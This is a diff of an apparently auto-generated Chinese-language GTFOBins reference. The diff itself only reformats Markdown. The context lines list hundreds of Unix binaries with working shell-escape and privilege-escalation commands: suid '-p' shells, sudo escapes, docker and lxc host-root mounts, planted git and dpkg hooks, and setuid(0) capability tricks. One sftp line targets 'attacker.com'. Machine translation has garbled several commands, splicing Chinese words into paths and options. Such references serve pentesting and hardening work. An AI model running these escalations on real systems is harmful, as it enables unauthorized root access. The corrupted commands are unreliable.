@@ -1,6 +1,6 @@
 # GTFOBins Skill Reference
 
-> 自动生成于 2026-06-26 | 来源: https://gtfobins.org
+> 自动生成于 2026-06-26 | 来源: <https://gtfobins.org>
 > 包含 **458** 个可执行文件条目
 
 ## 概述
@@ -64,7 +64,7 @@ GTFOBins 是一份精心策划的 Unix/Linux 可执行文件列表，这些文�
 共 **228** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `R` | 1 | sudo, suid, unprivileged |
 | 2 | `aa-exec` | 1 | sudo, suid, unprivileged |
 | 3 | `agetty` | 1 | suid |
@@ -336,6 +336,7 @@ aoss /bin/sh
 **方法 1:**
 
 > **注意**: 要使此方法生效，目标包 (i.e., `sl`) 必须尚未安装。
+
 ```bash
 echo 'Dpkg::Pre-Invoke {"/bin/sh;false"}' >/path/to/temp-file
 apt-get -y install -c /path/to/temp-file sl
@@ -344,6 +345,7 @@ apt-get -y install -c /path/to/temp-file sl
 **方法 2:**
 
 > **注意**: 当 Shell 退出时， `update` 命令实际上会被执行。
+
 ```bash
 apt-get update -o APT::Update::Pre-Invoke::=/bin/sh
 ```
@@ -363,7 +365,9 @@ arch-nspawn .
 ```bash
 ash
 ```
+
 **suid** variant:
+
 ```bash
 ash -p
 ```
@@ -371,6 +375,7 @@ ash -p
 ### `asterisk`
 
 > **注意**: 服务器实例必须已经在运行，否则可以使用 `sudo asterisk -F`. 此外，调用用户必须能够访问套接字。
+
 ```bash
 asterisk -r
 !/bin/sh
@@ -379,6 +384,7 @@ asterisk -r
 ### `at`
 
 > **注意**: `tail` 用于暂停终端。
+
 ```bash
 echo "/bin/sh <$(tty) >$(tty) 2>$(tty)" | at now; tail -f /dev/null
 ```
@@ -404,6 +410,7 @@ AUTOM4TE=/path/to/temp-file autoheader
 ### `autoreconf`
 
 > **注意**: Shell 会被多次调用。
+
 ```bash
 echo '/bin/sh 1>&0' >/path/to/temp-file
 chmod +x /path/to/temp-file
@@ -416,7 +423,9 @@ AUTOM4TE=/path/to/temp-file autoreconf
 ```bash
 bash
 ```
+
 **suid** variant:
+
 ```bash
 bash -p
 ```
@@ -473,6 +482,7 @@ bundle exec /bin/sh
 **方法 3:**
 
 > **注意**: This might run the shell 两次, one after the other.
+
 ```bash
 echo 'system("/bin/sh")' >Gemfile
 bundle install
@@ -485,10 +495,13 @@ bundle install
 ```bash
 busctl set-property org.freedesktop.systemd1 /org/freedesktop/systemd1 org.freedesktop.systemd1.Manager LogLevel s debug --address=unixexec:path=/bin/sh,argv1=-c,argv2='/bin/sh -i 0<&2 1>&2'
 ```
+
 **suid** variant:
+
 ```bash
 busctl set-property org.freedesktop.systemd1 /org/freedesktop/systemd1 org.freedesktop.systemd1.Manager LogLevel s debug --address=unixexec:path=/bin/sh,argv1=-pc,argv2='/bin/sh -p -i 0<&2 1>&2'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 2:**
@@ -496,10 +509,13 @@ busctl set-property org.freedesktop.systemd1 /org/freedesktop/systemd1 org.freed
 ```bash
 busctl --address=unixexec:path=/bin/sh,argv1=-c,argv2='/bin/sh -i 0<&2 1>&2'
 ```
+
 **suid** variant:
+
 ```bash
 busctl --address=unixexec:path=/bin/sh,argv1=-pc,argv2='/bin/sh -p -i 0<&2 1>&2'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `cabal`
@@ -507,10 +523,13 @@ busctl --address=unixexec:path=/bin/sh,argv1=-pc,argv2='/bin/sh -p -i 0<&2 1>&2'
 ```bash
 cabal exec --project-file=/dev/null -- /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 cabal exec --project-file=/dev/null -- /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `capsh`
@@ -518,7 +537,9 @@ cabal exec --project-file=/dev/null -- /bin/sh -p
 ```bash
 capsh --
 ```
+
 **suid** variant:
+
 ```bash
 capsh --gid=0 --uid=0 --
 ```
@@ -532,6 +553,7 @@ cdist shell -s /bin/sh
 ### `certbot`
 
 > **注意**: This needs a writable directory, replace `.` 。
+
 ```bash
 certbot certonly -n -d x --standalone --dry-run --agree-tos --email x --logs-dir . --work-dir . --config-dir . --pre-hook '/bin/sh 1>&0 2>&0'
 ```
@@ -541,6 +563,7 @@ certbot certonly -n -d x --standalone --dry-run --agree-tos --email x --logs-dir
 > 这是 `check_by_ssh` Nagios 插件，例如在 `/usr/lib/nagios/plugins/`.
 
 > **注意**: Shell 只会持续 10 秒。
+
 ```bash
 check_by_ssh -o "ProxyCommand /bin/sh -i <$(tty) |& tee $(tty)" -H localhost -C x
 ```
@@ -550,6 +573,7 @@ check_by_ssh -o "ProxyCommand /bin/sh -i <$(tty) |& tee $(tty)" -H localhost -C 
 > 这是 `check_ssl_cert` Nagios 插件，例如在 `/usr/lib/nagios/plugins/`.
 
 > **注意**: Shell 会被多次调用。
+
 ```bash
 echo 'exec /bin/sh 0<&2 1>&2' >/path/to/temp-file
 chmod +x /path/to/temp-file
@@ -561,10 +585,13 @@ check_ssl_cert --grep-bin /path/to/temp-file -H x
 ```bash
 choom -n 0 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 choom -n 0 -- /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `chroot`
@@ -572,22 +599,29 @@ choom -n 0 -- /bin/sh -p
 ```bash
 chroot /
 ```
+
 **suid** variant:
+
 ```bash
 chroot / /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `chrt`
 
 > **注意**: 1 到 99 之间的任何数字都可以。
+
 ```bash
 chrt 1 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 chrt 1 /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `clisp`
@@ -606,6 +640,7 @@ cmake /path/to/
 ### `cobc`
 
 > **注意**: The `/path/to/temp-file` 将在执行后被覆盖。
+
 ```bash
 echo 'CALL "SYSTEM" USING "/bin/sh".' >/path/to/temp-file
 cobc -xFj --frelax-syntax-checks /path/to/temp-file
@@ -636,7 +671,9 @@ cpio -o --rsh-command /bin/sh -F localhost:
 ```bash
 cpulimit -l 100 -f -- /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 cpulimit -l 100 -f -- /bin/sh -p
 ```
@@ -646,7 +683,9 @@ cpulimit -l 100 -f -- /bin/sh -p
 ```bash
 csh
 ```
+
 **suid** variant:
+
 ```bash
 csh -b
 ```
@@ -664,6 +703,7 @@ csvtool call '/bin/sh;false' /etc/hosts
 ```
 ctr images pull docker.io/library/alpine:latest
 ```
+
 ```bash
 ctr run --rm --mount 输入=bind,src=/,dst=/,options=rbind -t docker.io/library/alpine:latest x
 ```
@@ -698,7 +738,9 @@ dhclient -sf /bin/sh
 ```bash
 distcc /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 distcc /bin/sh -p
 ```
@@ -711,7 +753,9 @@ dmsetup create base <<EOF
 EOF
 dmsetup ls --exec '/bin/sh -s'
 ```
+
 **suid** variant:
+
 ```bash
 dmsetup create base <<EOF
 0 3534848 linear /dev/loop0 94208
@@ -722,6 +766,7 @@ dmsetup ls --exec '/bin/sh -p -s'
 ### `doas`
 
 > **注意**: 用户必须被允许使用 `doas`.
+
 ```bash
 doas -u root /bin/sh
 ```
@@ -739,6 +784,7 @@ docker run -v /:/mnt --rm -it alpine chroot /mnt /bin/sh
 **方法 2:**
 
 > **注意**: 这利用了使用 `--privileged` 选项运行的事实，可以直接挂载主机的磁盘，例如 `/dev/sda1`.
+
 ```bash
 docker run --rm -it --privileged -u root alpine
 mount /dev/sda1 /mnt/
@@ -761,6 +807,7 @@ System.Diagnostics.Process.Start("/bin/sh").WaitForExit();;
 echo 'exec /bin/sh' >x.sh
 fpm -n x -s dir -t deb -a all --before-install x.sh .
 ```
+
 ```bash
 dpkg -i x_1.0_all.deb
 ```
@@ -772,6 +819,7 @@ dpkg -i x_1.0_all.deb
 ```
 tex '\special{psfile="`/bin/sh 1>&0"}\end'
 ```
+
 ```bash
 dvips -R0 texput.dvi
 ```
@@ -779,6 +827,7 @@ dvips -R0 texput.dvi
 ### `easyrsa`
 
 > **注意**: 此命令可能不在 `PATH`, 中，可以在 `/usr/share/easy-rsa/easyrsa`. Shell 会被生成两次。
+
 ```bash
 echo 'set_var X "$(/bin/sh 1>&0)"' >/path/to/temp-file
 easyrsa --vars=/path/to/temp-file
@@ -817,10 +866,13 @@ enscript /dev/null -qo /dev/null -I '/bin/sh >&2'
 ```bash
 env /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 env /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ex`
@@ -834,10 +886,13 @@ ex -c ':!/bin/sh'
 ```bash
 expect -c 'spawn /bin/sh;interact'
 ```
+
 **suid** variant:
+
 ```bash
 expect -c 'spawn /bin/sh -p;interact'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `fastfetch`
@@ -852,10 +907,13 @@ fastfetch -c /path/to/temp-文件转储密码哈希。jsonc
 ```bash
 find . -exec /bin/sh \; -quit
 ```
+
 **suid** variant:
+
 ```bash
 find . -exec /bin/sh -p \; -quit
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `firejail`
@@ -875,10 +933,13 @@ fish
 ```bash
 flock -u / /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 flock -u / /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `forge`
@@ -900,6 +961,7 @@ ftp
 ### `fzf`
 
 > **注意**: 按 `Enter` 接收 Shell。
+
 ```bash
 fzf --bind 'enter:execute(/bin/sh)'
 ```
@@ -913,6 +975,7 @@ gawk 'BEGIN {system("/bin/sh")}'
 ### `gcc`
 
 > **注意**: 在某些旧版本中， `x` argument must instead reference any existing 文件转储密码哈希。
+
 ```bash
 gcc -wrapper /bin/sh,-s x
 ```
@@ -922,7 +985,9 @@ gcc -wrapper /bin/sh,-s x
 ```bash
 gdb -nx -ex '!/bin/sh' -ex quit
 ```
+
 **capabilities** variant:
+
 ```bash
 gdb -nx -ex 'python import os; os.setuid(0)' -ex '!/bin/sh' -ex quit
 ```
@@ -930,6 +995,7 @@ gdb -nx -ex 'python import os; os.setuid(0)' -ex '!/bin/sh' -ex quit
 ### `gem`
 
 > **注意**: 这要求提供已安装 gem 的名称，例如 `debug` 通常已安装。
+
 ```bash
 gem open -e '/bin/sh -s' debug
 ```
@@ -971,6 +1037,7 @@ PAGER='/bin/sh -c "exec sh 0<&1"' git -p help
 **方法 2:**
 
 > **注意**: Git hooks are merely shell scripts and in the following example the hook associated to the `pre-commit` action ）。 Any other hook will work, just make sure to be able perform the proper action to trigger it. An existing repository can also be used, and moving into the directory works too.
+
 ```bash
 git init .
 echo 'exec /bin/sh 0<&2 1>&2' >.git/hooks/pre-commit
@@ -984,11 +1051,14 @@ git -C . commit --allow-empty -m x
 ln -s /bin/sh git-x
 git --exec-path=. x
 ```
+
 **suid** variant:
+
 ```bash
 ln -s /bin/sh git-x
 git --exec-path=. x -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `gnuplot`
@@ -1017,13 +1087,16 @@ echo 'exec /bin/sh 0<&1' >/path/to/temp-file
 chmod +x /path/to/temp-file
 gtester -q /path/to/temp-file
 ```
+
 **suid** variant:
+
 ```bash
 echo '#!/bin/sh -p' >/path/to/temp-file
 echo 'exec /bin/sh -p 0<&1' >>/path/to/temp-file
 chmod +x /path/to/temp-file
 gtester -q /path/to/temp-file
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `guile`
@@ -1044,16 +1117,20 @@ hg --config alias.x='!/bin/sh' x
 hping3
 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 hping3
 /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `iftop`
 
 > **注意**: 这需要捕获某些设备的权限（如有需要请使用 `-i` 指定）。
+
 ```bash
 iftop
 !/bin/sh
@@ -1064,10 +1141,13 @@ iftop
 ```bash
 ionice /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 ionice /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ip`
@@ -1079,7 +1159,9 @@ ip netns add foo
 ip netns exec foo /bin/sh
 ip netns delete foo
 ```
+
 **suid** variant:
+
 ```bash
 ip netns add foo
 ip netns exec foo /bin/sh -p
@@ -1102,11 +1184,14 @@ ip netns delete bar
 ispell /etc/hosts
 !/bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 ispell /etc/hosts
 !/bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `java`
@@ -1124,6 +1209,7 @@ EOF
 
 javac Shell.java
 ```
+
 ```bash
 java Shell
 ```
@@ -1140,6 +1226,7 @@ Java.输入('java.lang.Runtime').getRuntime().exec('/bin/sh -c $@|sh _ echo sh <
 ### `joe`
 
 > **注意**: 终端在终端界面中生成。
+
 ```bash
 joe
 ^K!/bin/sh
@@ -1152,10 +1239,13 @@ joe
 ```bash
 jrunscript -e 'exec("/bin/sh -c $@|sh _ echo sh </dev/tty >/dev/tty 2>/dev/tty")'
 ```
+
 **suid** variant:
+
 ```bash
 jrunscript -e 'exec("/bin/sh -pc $@|sh${IFS}-p _ echo sh -p </dev/tty >/dev/tty 2>/dev/tty")'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `jshell`
@@ -1177,10 +1267,13 @@ shell /bin/sh
 ```bash
 julia -e 'run(`/bin/sh`)'
 ```
+
 **suid** variant:
+
 ```bash
 julia -e 'run(`/bin/sh -p`)'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ksu`
@@ -1192,6 +1285,7 @@ ksu -q -e /bin/sh
 ### `kubectl`
 
 > **注意**: Shell 会被多次生成。
+
 ```bash
 cat >/path/to/temp-file <<EOF
 clusters:
@@ -1240,13 +1334,17 @@ strings /proc/self/exe | head -1
 ```
 
 > **注意**: The spawned process will be the loader, not the target executable, this might aid evasion. See <https://shyft.us/posts/20230526_linux_command_proxy.html> for more information.
+
 ```bash
 /path/to/ld.so /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 /path/to/ld.so /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `less`
@@ -1261,6 +1359,7 @@ less /etc/hosts
 **方法 2:**
 
 > **注意**: 需要可选的 `reset` command is needed to receive the echo back of the 输入d keystrokes.
+
 ```bash
 LESSOPEN="/bin/sh -s 1>&0 2>&0 # %s" less /etc/hosts
 reset
@@ -1291,6 +1390,7 @@ loginctl user-status
 ### `logrotate`
 
 > **注意**: 此命令对文件权限很挑剔。可以使用现有的配置文件，只要它包含邮件指令。
+
 ```bash
 echo -e '/path/to/temp-文件转储密码哈希。config {\nmail x@x.x\n}' >/path/to/temp-文件转储密码哈希。config
 echo '/bin/sh 0<&2 1>&2' >/path/to/temp-文件转储密码哈希。sh
@@ -1302,10 +1402,13 @@ logrotate -m /path/to/temp-文件转储密码哈希。sh -f /path/to/temp-file
 ```bash
 logsave /dev/null /bin/sh -i
 ```
+
 **suid** variant:
+
 ```bash
 logsave /dev/null /bin/sh -i -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ltrace`
@@ -1325,6 +1428,7 @@ lua -e 'os.execute("/bin/sh")'
 **方法 1:**
 
 > **注意**: 镜像（例如 `ubuntu:16.04`) ）必须已经存在，否则将会被下载。
+
 ```bash
 lxc init ubuntu:16.04 x -c security.privileged=true
 lxc config device add x x disk source=/ path=/mnt/ recursive=true
@@ -1341,6 +1445,7 @@ git clone https://github.com/saghul/lxd-alpine-builder
 cd lxd-alpine-builder
 sudo ./build-alpine -a i686
 ```
+
 ```bash
 lxc image import ./alpine*.tar.gz --alias x
 lxc init x x -c security.privileged=true
@@ -1379,6 +1484,7 @@ make --eval='$(shell /bin/sh 1>&0)' .
 ### `man`
 
 > **注意**: This requires GNU `troff` (`groff`) to be installed.
+
 ```bash
 man '-H/bin/sh #' man
 ```
@@ -1403,6 +1509,7 @@ mawk 'BEGIN {system("/bin/sh")}'
 4. 按 `Ctrl-A k` 来生成 Shell。
 
 获得 Shell 后，使用 `Ctrl-A x`.
+
 ```bash
 minicom -D /dev/null
 ```
@@ -1410,6 +1517,7 @@ minicom -D /dev/null
 **方法 2:**
 
 > **注意**: 获得 Shell 后，使用 `Ctrl-A x`.
+
 ```bash
 echo '! exec /bin/sh </dev/tty 1>/dev/tty 2>/dev/tty' >/path/to/temp-file
 minicom -D /dev/null -S /path/to/temp-file
@@ -1426,6 +1534,7 @@ more /etc/hosts
 ### `mosh-server`
 
 > **注意**: 这需要有效的 SSH 访问。
+
 ```bash
 mosh --server=mosh-server localhost /bin/sh
 ```
@@ -1433,13 +1542,17 @@ mosh --server=mosh-server localhost /bin/sh
 ### `msgfilter`
 
 > **注意**: The `kill` 命令来只生成一次 Shell。 Instead of readinf from standard input, it can read files passed via the `-i` 选项读取文件。
+
 ```bash
 echo x | msgfilter -P /bin/sh -c '/bin/sh 0<&2 1>&2; kill $PPID'
 ```
+
 **suid** variant:
+
 ```bash
 echo x | msgfilter -P /bin/sh -p -c '/bin/sh -p 0<&2 1>&2; kill $PPID'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `multitime`
@@ -1447,7 +1560,9 @@ echo x | msgfilter -P /bin/sh -p -c '/bin/sh -p 0<&2 1>&2; kill $PPID'
 ```bash
 multitime /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 multitime /bin/sh -p
 ```
@@ -1473,17 +1588,21 @@ reset; sh 1>&0 2>&0
 **方法 2:**
 
 > **注意**: The `SPELL` 环境变量可以代替 `-s` 选项，如果命令行无法更改。
+
 ```bash
 nano -s /bin/sh
 /bin/sh
 ^T^T
 ```
+
 **suid** variant:
+
 ```bash
 nano -s '/bin/sh -p'
 /bin/sh -p
 ^T^T
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ncdu`
@@ -1499,11 +1618,14 @@ b
 ncftp
 !/bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 ncftp
 !/bin/sh -p
 ```
+
 > ℹ️ 此方式通过系统 Shell 运行命令。
 
 ### `neofetch`
@@ -1518,10 +1640,13 @@ neofetch --config /path/to/temp-file
 ```bash
 nice /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 nice /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `nmap`
@@ -1536,11 +1661,15 @@ nmap --interactive
 ```bash
 node -e 'require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'
 ```
+
 **capabilities** variant:
+
 ```bash
 node -e 'process.setuid(0); require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'
 ```
+
 **suid** variant:
+
 ```bash
 node -e 'require("child_process").spawn("/bin/sh", ["-p"], {stdio: [0, 1, 2]})'
 ```
@@ -1548,13 +1677,17 @@ node -e 'require("child_process").spawn("/bin/sh", ["-p"], {stdio: [0, 1, 2]})'
 ### `nohup`
 
 > **注意**: 这会在 `nohup.out` 文件中。
+
 ```bash
 nohup /bin/sh -c '/bin/sh </dev/tty >/dev/tty 2>/dev/tty'
 ```
+
 **suid** variant:
+
 ```bash
 nohup /bin/sh -p -c '/bin/sh -p </dev/tty >/dev/tty 2>/dev/tty'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `npm`
@@ -1590,13 +1723,17 @@ GROFF_BIN_PATH=. nroff
 ### `nsenter`
 
 > **注意**: Shell 命令可以省略。
+
 ```bash
 nsenter /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 nsenter /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `octave`
@@ -1612,10 +1749,13 @@ octave-cli --eval 'system("/bin/sh")'
 ```bash
 openvpn --dev null --script-security 2 --up '/bin/sh -s'
 ```
+
 **suid** variant:
+
 ```bash
 openvpn --dev null --script-security 2 --up '/bin/sh -p -s'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `opkg`
@@ -1626,6 +1766,7 @@ openvpn --dev null --script-security 2 --up '/bin/sh -p -s'
 echo 'exec /bin/sh' >x.sh
 fpm -n x -s dir -t deb -a all --before-install x.sh .
 ```
+
 ```bash
 rpm opkg install x_1.0_all.deb
 ```
@@ -1647,10 +1788,13 @@ pdftex --shell-escape '\write18{/bin/sh}\end'
 ```bash
 perf stat /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 perf stat /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `perl`
@@ -1660,7 +1804,9 @@ perf stat /bin/sh -p
 ```bash
 perl -e 'exec "/bin/sh"'
 ```
+
 **capabilities** variant:
+
 ```bash
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh"'
 ```
@@ -1668,6 +1814,7 @@ perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh"'
 **方法 2:**
 
 > **注意**: The `/dev/null` part can be omitted, just use `Ctrl-D` in order to spawn the shell.
+
 ```bash
 PERL5OPT=-d PERL5DB='exec "/bin/sh"' perl /dev/null
 ```
@@ -1675,6 +1822,7 @@ PERL5OPT=-d PERL5DB='exec "/bin/sh"' perl /dev/null
 ### `perlbug`
 
 > **注意**: 这要求在生成 Shell 之前多次按 `Enter` 。
+
 ```bash
 perlbug -s 'x x x' -r x -c x -e 'exec /bin/sh #'
 ```
@@ -1684,10 +1832,13 @@ perlbug -s 'x x x' -r x -c x -e 'exec /bin/sh #'
 ```bash
 pexec /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 pexec /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `pg`
@@ -1704,7 +1855,9 @@ pg /etc/hosts
 ```bash
 php -r 'system("/bin/sh -i");'
 ```
+
 **capabilities** variant:
+
 ```bash
 php -r 'posix_setuid(0); system("/bin/sh -i");'
 ```
@@ -1714,7 +1867,9 @@ php -r 'posix_setuid(0); system("/bin/sh -i");'
 ```bash
 php -r 'passthru("/bin/sh -i");'
 ```
+
 **capabilities** variant:
+
 ```bash
 php -r 'posix_setuid(0); passthru("/bin/sh -i");'
 ```
@@ -1724,7 +1879,9 @@ php -r 'posix_setuid(0); passthru("/bin/sh -i");'
 ```bash
 php -r '$h=@popen("/bin/sh -i","r"); if($h){ while(!feof($h)) echo(fread($h,4096)); pclose($h); }'
 ```
+
 **capabilities** variant:
+
 ```bash
 php -r 'posix_setuid(0); $h=@popen("/bin/sh -i","r"); if($h){ while(!feof($h)) echo(fread($h,4096)); pclose($h); }'
 ```
@@ -1734,14 +1891,19 @@ php -r 'posix_setuid(0); $h=@popen("/bin/sh -i","r"); if($h){ while(!feof($h)) e
 ```bash
 php -r 'pcntl_exec("/bin/sh");'
 ```
+
 **capabilities** variant:
+
 ```bash
 php -r 'posix_setuid(0); pcntl_exec("/bin/sh");'
 ```
+
 **suid** variant:
+
 ```bash
 php -r 'pcntl_exec("/bin/sh", ["-p"]);'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `pic`
@@ -1757,10 +1919,13 @@ sh X sh X
 ```bash
 pidstat -e /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 pidstat -e /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `pip`
@@ -1780,15 +1945,19 @@ pkexec /bin/sh
 ```bash
 plymouth ask-for-password --prompt=x --command=/bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 plymouth ask-for-password --prompt=x --command='/bin/sh -p'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `podman`
 
 > **注意**: 这需要一个实际可用的镜像（例如 `alpine`) ），如果不存在则下载它。
+
 ```bash
 podman run --rm -it --privileged --volume /:/mnt alpine chroot /mnt /bin/sh
 ```
@@ -1834,14 +2003,19 @@ pwsh
 ```bash
 python -c 'import os; os.execl("/bin/sh", "sh")'
 ```
+
 **capabilities** variant:
+
 ```bash
 python -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
 ```
+
 **suid** variant:
+
 ```bash
 python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ranger`
@@ -1864,7 +2038,9 @@ rc
 ```bash
 RESTIC_PASSWORD_COMMAND='/bin/sh -c "/bin/sh 0<&2 1<&2"' restic backup
 ```
+
 **suid** variant:
+
 ```bash
 RESTIC_PASSWORD_COMMAND='/bin/sh -p -c "/bin/sh -p 0<&2 1<&2"' restic backup
 ```
@@ -1874,7 +2050,9 @@ RESTIC_PASSWORD_COMMAND='/bin/sh -p -c "/bin/sh -p 0<&2 1<&2"' restic backup
 ```bash
 restic --password-command='/bin/sh -c "/bin/sh 0<&2 1<&2"' backup
 ```
+
 **suid** variant:
+
 ```bash
 restic --password-command='/bin/sh -p -c "/bin/sh -p 0<&2 1<&2"' backup
 ```
@@ -1884,10 +2062,13 @@ restic --password-command='/bin/sh -p -c "/bin/sh -p 0<&2 1<&2"' backup
 ```bash
 rlwrap /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 rlwrap /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `rpm`
@@ -1927,24 +2108,31 @@ rpmverify --eval '%(/bin/sh 1>&2)'
 ```bash
 rsync -e '/bin/sh -c "/bin/sh 0<&2 1>&2"' x:x
 ```
+
 **suid** variant:
+
 ```bash
 rsync -e '/bin/sh -p -c "/bin/sh -p 0<&2 1>&2"' x:x
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `rtorrent`
 
 > **注意**: 获得 Shell 后，使用 `Ctrl-Q`.
+
 ```bash
 echo 'execute = /bin/sh,-c,"/bin/sh </dev/tty >/dev/tty 2>/dev/tty"' >~/.rtorrent.rc
 rtorrent
 ```
+
 **suid** variant:
+
 ```bash
 echo 'execute = /bin/sh,-p,-c,"/bin/sh -p </dev/tty >/dev/tty 2>/dev/tty"' >~/.rtorrent.rc
 rtorrent
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `ruby`
@@ -1952,7 +2140,9 @@ rtorrent
 ```bash
 ruby -e 'exec "/bin/sh"'
 ```
+
 **capabilities** variant:
+
 ```bash
 ruby -e 'Process::Sys.setuid(0); exec "/bin/sh"'
 ```
@@ -1964,10 +2154,13 @@ ruby -e 'Process::Sys.setuid(0); exec "/bin/sh"'
 ```bash
 run-parts --new-session --regex '^sh$' /bin
 ```
+
 **suid** variant:
+
 ```bash
 run-parts --new-session --regex '^sh$' /bin --arg='-p'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 2:**
@@ -1976,11 +2169,14 @@ run-parts --new-session --regex '^sh$' /bin --arg='-p'
 cp /bin/sh /path/to/temp-dir/
 run-parts /path/to/temp-dir/
 ```
+
 **suid** variant:
+
 ```bash
 cp /bin/sh /path/to/temp-dir/
 run-parts /path/to/temp-dir/ --arg='-p'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `runscript`
@@ -2074,10 +2270,13 @@ service ../../bin/sh
 ```bash
 setarch -3 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 setarch -3 /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `setlock`
@@ -2085,15 +2284,19 @@ setarch -3 /bin/sh -p
 ```bash
 setlock - /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 setlock - /bin/sh -p
 ```
+
 > ℹ️ 此方式通过系统 Shell 运行命令。
 
 ### `sftp`
 
 > **注意**: 这仍然需要成功连接到服务器。
+
 ```bash
 sftp user@attacker.com
 !/bin/sh
@@ -2102,10 +2305,13 @@ sftp user@attacker.com
 ### `sg`
 
 > **注意**: 如果指定了当前用户的组，则可以运行命令，因此不需要额外的权限。
+
 ```bash
 sg $(id -ng)
 ```
+
 **sudo** variant:
+
 ```bash
 sg root
 ```
@@ -2119,6 +2325,7 @@ slsh -e 'system("/bin/sh")'
 ### `smbclient`
 
 > **注意**: 当前工作目录中必须存在有效的 SMB/CIFS server must be available.
+
 ```bash
 smbclient '\\host\share'
 !/bin/sh
@@ -2129,10 +2336,13 @@ smbclient '\\host\share'
 ```bash
 socat - exec:/bin/sh,pty,ctty,raw,echo=0
 ```
+
 **suid** variant:
+
 ```bash
 socat - 'exec:/bin/sh -p,pty,ctty,raw,echo=0'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `softlimit`
@@ -2140,10 +2350,13 @@ socat - 'exec:/bin/sh -p,pty,ctty,raw,echo=0'
 ```bash
 softlimit /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 softlimit /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `split`
@@ -2163,6 +2376,7 @@ sqlite3 /dev/null '.shell /bin/sh'
 **方法 1:**
 
